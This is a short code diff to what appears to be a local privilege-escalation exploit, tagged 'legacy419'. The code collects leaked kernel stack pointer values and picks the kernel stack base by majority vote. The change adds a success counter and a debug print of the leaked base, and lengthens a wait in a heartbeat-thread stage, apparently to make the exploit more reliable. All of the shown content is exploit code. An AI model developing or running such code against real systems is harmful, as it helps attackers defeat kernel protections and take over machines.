@@ -238,12 +238,13 @@ namespace lsprivilege::session::backend {
             std::vector<Prec> rs(N);
             uint64_t blocks[64]{};
             int bcnt[64]{};
-            int nb = 0, best = 0;
+            int nb = 0, best = 0, ok = 0;
             uint64_t maj = 0;
             const int n = collect(rs.data(), static_cast<int>(N), 60, 0, 400000L);
             for (size_t i = 0; i < static_cast<size_t>(n); i++) {
                 uint64_t sp = rs[i].sp;
                 if ((sp >> 40) != 0xffffffULL) continue;
+                ok++;
                 uint64_t b = sp & ~0x3fffULL;
                 int k;
                 for (k = 0; k < nb; k++) if (blocks[k] == b) break;
@@ -251,6 +252,8 @@ namespace lsprivilege::session::backend {
                 if (++bcnt[k] > best) { best = bcnt[k]; maj = b; }
             }
             s.stack_base = maj;
+            pr_info("legacy419: stack leak n=%d ok=%d votes=%d base=%016llx\n",
+                    n, ok, best, (unsigned long long) maj);
         }
 
         void *h_thr(void *arg) {
@@ -422,7 +425,7 @@ namespace lsprivilege::session::backend {
             s.hb_go = 1; __sync_synchronize();
             for (int i = 0; i < 3000 && !s.hb_started; i++) ms(1);
             pr_info("legacy419: hb started=%d\n", s.hb_started);
-            ms(300);
+            ms(1500);
             pr_info("legacy419: hb done=%d ret=%d\n", s.hb_done, s.hb_ret);
             cleanup_stage(s);
             return true;
